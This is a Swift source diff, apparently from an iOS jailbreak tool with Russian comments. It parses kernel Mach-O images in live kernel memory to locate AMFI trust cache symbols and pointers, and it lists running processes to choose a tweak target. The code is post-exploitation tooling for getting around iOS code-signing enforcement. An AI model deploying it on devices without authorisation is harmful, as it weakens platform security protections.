+                let interesting = id.contains("amfi") || id.contains("mobilefileintegrity") ||
+                    id.contains("trust") || id.contains("kernel")
+                guard interesting else { continue }
+                let runtime = entry.vmaddr &+ slide
+                if let image = KernelImage(identifier: entry.id, runtimeBase: runtime, slide: slide) {
+                    images.append(image)
+                }
+            }
+            details.append("образы ядра: \(images.map { $0.identifier }.joined(separator: ", "))")
+            return images
+        }
+
+        init?(identifier: String, runtimeBase: UInt64, slide: UInt64) {
+            guard let header = KernelTrustCache.readBytes(runtimeBase, 32),
+                  let magic = KernelTrustCache.le32(header, 0),
+                  magic == 0xFEEDFACF,
+                  let ncmds = KernelTrustCache.le32(header, 16),
+                  let sizeofcmds = KernelTrustCache.le32(header, 20),
+                  ncmds > 0, ncmds < 8192, sizeofcmds >= 8, sizeofcmds <= 0x80000 else {
+                return nil
+            }
+            guard let commands = KernelTrustCache.readBytes(runtimeBase + 32, Int(sizeofcmds)) else {
+                return nil
+            }
+            var segments: [Segment] = []
+            var symtab: SymbolTable?
+            var filesets: [FilesetEntry] = []
+            var offset = 0
+            for _ in 0..<ncmds {
+                guard offset + 8 <= commands.count,
+                      let cmd = KernelTrustCache.le32(commands, offset),
+                      let cmdsize = KernelTrustCache.le32(commands, offset + 4),
+                      cmdsize >= 8, offset + Int(cmdsize) <= commands.count else { break }
+                let size = Int(cmdsize)
+                if cmd == 0x19, size >= 72 { // LC_SEGMENT_64
+                    let nameData = commands.subdata(in: offset + 8..<offset + 24)
+                    var name = String(data: nameData, encoding: .ascii) ?? ""
+                    name = name.trimmingCharacters(in: CharacterSet(charactersIn: "\0"))
+                    let vmaddr = KernelTrustCache.le64(commands, offset + 24) ?? 0
+                    let vmsize = KernelTrustCache.le64(commands, offset + 32) ?? 0
+                    let fileoff = KernelTrustCache.le64(commands, offset + 40) ?? 0
+                    let filesize = KernelTrustCache.le64(commands, offset + 48) ?? 0
+                    segments.append(Segment(name: name, vmaddr: vmaddr, vmsize: vmsize,
+                                            fileoff: fileoff, filesize: filesize))
+                } else if cmd == 0x2, size >= 24 { // LC_SYMTAB
+                    let symoff = KernelTrustCache.le32(commands, offset + 8) ?? 0
+                    let nsyms = KernelTrustCache.le32(commands, offset + 12) ?? 0
+                    let stroff = KernelTrustCache.le32(commands, offset + 16) ?? 0
+                    let strsize = KernelTrustCache.le32(commands, offset + 20) ?? 0
+                    symtab = SymbolTable(symoff: symoff, nsyms: nsyms, stroff: stroff, strsize: strsize)
+                } else if cmd == 0x80000035, size >= 32 { // LC_FILESET_ENTRY
+                    let vmaddr = KernelTrustCache.le64(commands, offset + 8) ?? 0
+                    let entryId = KernelTrustCache.le32(commands, offset + 24) ?? 0
+                    let stringStart = offset + Int(entryId)
+                    if entryId < UInt32(size), stringStart < offset + size {
+                        var bytes: [UInt8] = []
+                        var cursor = stringStart
+                        while cursor < offset + size, bytes.count < 128 {
+                            let byte = commands[cursor]
+                            if byte == 0 { break }
+                            bytes.append(byte)
+                            cursor += 1
+                        }
+                        let id = String(decoding: bytes, as: UTF8.self)
+                        filesets.append(FilesetEntry(vmaddr: vmaddr, id: id))
+                    }
+                }
+                offset += size
+            }
+            guard let text = segments.first(where: { $0.name == "__TEXT" }) ?? segments.first else {
+                return nil
+            }
+            self.identifier = identifier
+            self.runtimeBase = runtimeBase
+            self.slide = slide
+            self.textVMAddr = text.vmaddr
+            self.segments = segments
+            self.symtab = symtab
+            self.filesetEntries = filesets
+        }
+
+        func runtimeAddress(forFileOffset fileOffset: UInt64) -> UInt64? {
+            for segment in segments where segment.filesize > 0 {
+                if fileOffset >= segment.fileoff, fileOffset < segment.fileoff + segment.filesize {
+                    let runtimeSegment = runtimeBase &+ (segment.vmaddr &- textVMAddr)
+                    return runtimeSegment &+ (fileOffset &- segment.fileoff)
+                }
+            }
+            return nil
+        }
+
+        func trustCacheSymbolCandidates(details: inout [String]) -> [(name: String, address: UInt64)] {
+            guard let symtab = symtab, symtab.nsyms > 0, symtab.nsyms <= 2_000_000,
+                  symtab.strsize > 0, symtab.strsize <= 64 * 1024 * 1024 else {
+                details.append("\(identifier): таблица символов недоступна")
+                return []
+            }
+            // 1. Строковая таблица: собираем смещения имён с trust и cache.
+            var nameOffsets: [UInt32: String] = [:]
+            let chunkSize: UInt32 = 262_144
+            var carry = Data()
+            var carryStart: UInt32 = 0
+            var consumed: UInt32 = 0
+            let scanLimit = min(symtab.strsize, 8 * 1024 * 1024)
+            while consumed < scanLimit, nameOffsets.count <= 512 {
+                let size = min(chunkSize, scanLimit - consumed)
+                guard let address = runtimeAddress(forFileOffset: UInt64(symtab.stroff + consumed)),
+                      let chunk = KernelTrustCache.readBytes(address, Int(size)) else { break }
+                let combined = carry + chunk
+                let bytes = [UInt8](combined)
+                var nameStart = 0
+                var cursor = 0
+                while cursor < bytes.count {
+                    if bytes[cursor] == 0 {
+                        if cursor > nameStart, cursor - nameStart <= 128 {
+                            let name = String(decoding: bytes[nameStart..<cursor], as: UTF8.self)
+                            let lower = name.lowercased()
+                            if lower.contains("trust"), lower.contains("cache"),
+                               !name.isEmpty, nameOffsets.count <= 512 {
+                                nameOffsets[carryStart + UInt32(nameStart)] = name
+                            }
+                        }
+                        nameStart = cursor + 1
+                    }
+                    cursor += 1
+                }
+                if nameStart < bytes.count {
+                    carry = Data(bytes[nameStart..<bytes.count])
+                    carryStart = carryStart + UInt32(nameStart)
+                } else {
+                    carry = Data()
+                    carryStart = carryStart + UInt32(bytes.count)
+                }
+                consumed += size
+            }
+            guard !nameOffsets.isEmpty else { return [] }
+            // 2. Таблица nlist_64: сопоставляем strx и n_value.
+            var result: [(name: String, address: UInt64)] = []
+            let entriesPerChunk = 2048
+            var symbolIndex: UInt32 = 0
+            while symbolIndex < symtab.nsyms, result.count <= 64 {
+                let batch = min(UInt32(entriesPerChunk), symtab.nsyms - symbolIndex)
+                let offset = UInt64(symtab.symoff) + UInt64(symbolIndex) * 16
+                guard let address = runtimeAddress(forFileOffset: offset),
+                      let chunk = KernelTrustCache.readBytes(address, Int(batch) * 16) else { break }
+                for index in 0..<Int(batch) {
+                    let base = index * 16
+                    guard let strx = KernelTrustCache.le32(chunk, base),
+                          let name = nameOffsets[strx],
+                          let value = KernelTrustCache.le64(chunk, base + 8), value != 0 else { continue }
+                    result.append((name, value))
+                }
+                symbolIndex += batch
+            }
+            // Предпочитаем имена со словом list (указатель на список/таблицу).
+            result.sort { lhs, rhs in
+                let l = lhs.name.lowercased().contains("list")
+                let r = rhs.name.lowercased().contains("list")
+                if l != r { return l }
+                return lhs.name < rhs.name
+            }
+            details.append("\(identifier): символов-кандидатов trust cache: \(result.count)")
+            return result
+        }
+
+        func scanDataSegmentPointers(details: inout [String]) -> Header? {
+            let wanted: Set<String> = ["__DATA_CONST", "__DATA", "__DATA_DIRTY"]
+            for segment in segments where wanted.contains(segment.name) {
+                let scanBytes = min(segment.vmsize, 4 * 1024 * 1024)
+                guard scanBytes >= 8 else { continue }
+                let runtimeSegment = runtimeBase &+ (segment.vmaddr &- textVMAddr)
+                var candidatePointers = Set<UInt64>()
+                let chunkSize = 512 * 1024
+                var scanned: UInt64 = 0
+                while scanned < scanBytes, candidatePointers.count <= 1024 {
+                    let size = Int(min(UInt64(chunkSize), scanBytes - scanned))
+                    guard let chunk = KernelTrustCache.readBytes(runtimeSegment + scanned, size) else { break }
+                    let words = size / 8
+                    for word in 0..<words {
+                        guard let raw = KernelTrustCache.le64(chunk, word * 8) else { continue }
+                        if KernelTrustCache.isKernelPointer(raw) {
+                            candidatePointers.insert(raw)
+                            if candidatePointers.count > 1024 { break }
+                        }
+                    }
+                    scanned += UInt64(size)
+                }
+                for pointer in candidatePointers.prefix(1024) {
+                    if let header = KernelTrustCache.validateHeader(at: pointer) {
+                        details.append("\(identifier): указатель на trust cache в сегменте \(segment.name)")
+                        return header
+                    }
+                }
+            }
+            return nil
+        }
+    }
+}
+
+// MARK: - Process state
+
+/// Наблюдение за процессами (состояние после запуска Sileo/целевого процесса твика).
+enum ProcessInspector {
+    private static func snapshot() -> [(pid: pid_t, comm: String)] {
+        var mib: [Int32] = [CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0]
+        var size = 0
+        guard sysctl(&mib, 4, nil, &size, nil, 0) == 0, size > 0 else { return [] }
+        var buffer = [UInt8](repeating: 0, count: size)
+        guard sysctl(&mib, 4, &buffer, &size, nil, 0) == 0, size > 0 else { return [] }
+        let stride = MemoryLayout<kinfo_proc>.stride
+        guard stride > 0 else { return [] }
+        let count = size / stride
+        var result: [(pid: pid_t, comm: String)] = []
+        for index in 0..<count {
+            let pid = buffer.withUnsafeBytes { raw -> pid_t in
+                let info = raw.loadUnaligned(fromByteOffset: index * stride, as: kinfo_proc.self)
+                return info.kp_proc.p_pid
+            }
+            guard pid > 0 else { continue }
+            let comm = buffer.withUnsafeBytes { raw -> String in
+                let info = raw.loadUnaligned(fromByteOffset: index * stride, as: kinfo_proc.self)
+                var tuple = info.kp_proc.p_comm
+                let bytes = withUnsafeBytes(of: &tuple) { rawTuple -> [UInt8] in
+                    return Array(rawTuple.prefix(while: { $0 != 0 }))
+                }
+                return String(decoding: bytes, as: UTF8.self)
+            }
+            result.append((pid, comm))
+        }
+        return result
+    }
+
+    /// Ищет запущенный процесс по имени p_comm через sysctl KERN_PROC_ALL.
+    static func runningProcess(named name: String) -> pid_t? {
+        return snapshot().first(where: { $0.comm == name })?.pid
+    }
+
+    /// Имена запущенных процессов (для выбора цели твика).
+    static func runningProcessNames() -> [String] {
+        return Array(Set(snapshot().map { $0.comm }.filter { !$0.isEmpty })).sorted()
     }
 }
